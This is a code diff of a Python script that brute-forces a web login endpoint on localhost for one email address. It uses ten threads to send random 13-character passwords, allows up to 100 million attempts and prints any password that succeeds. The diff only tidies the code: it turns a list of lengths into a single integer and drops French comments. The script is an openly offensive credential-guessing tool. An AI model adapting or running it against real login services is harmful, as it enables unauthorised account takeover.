@@ -6,17 +6,17 @@ from concurrent.futures import ThreadPoolExecutor
 import time
 
 chars = string.ascii_letters + string.digits + '! '
-lengths = [13]
+lengths = 13
 url = "http://localhost:3000/api/auth/login"
 email = "tea@gmail.com"
-max_workers = 10  # moins de threads
+max_workers = 10
 max_attempts = 100000000
 
 found = threading.Event()
 attempt_count = 0
 attempt_lock = threading.Lock()
 
-session = requests.Session()  # session réutilisable
+session = requests.Session()
 
 def generate_random_password(length):
     return ''.join(secrets.choice(chars) for _ in range(length))
@@ -24,7 +24,7 @@ def generate_random_password(length):
 def try_password():
     global attempt_count
     while not found.is_set():
-        password = generate_random_password(secrets.choice(lengths))
+        password = generate_random_password(lengths)
         payload = {
             "email": email,
             "password": password
@@ -39,10 +39,10 @@ def try_password():
                 print(f"##### Mot de passe : {password}")
                 found.set()
 
-            response.close()  # libérer la connexion
+            response.close()
 
         except Exception as e:
-            print(f"❌ Erreur : {e}")
+            print(f"Erreur : {e}")
 
         time.sleep(0.01)
 
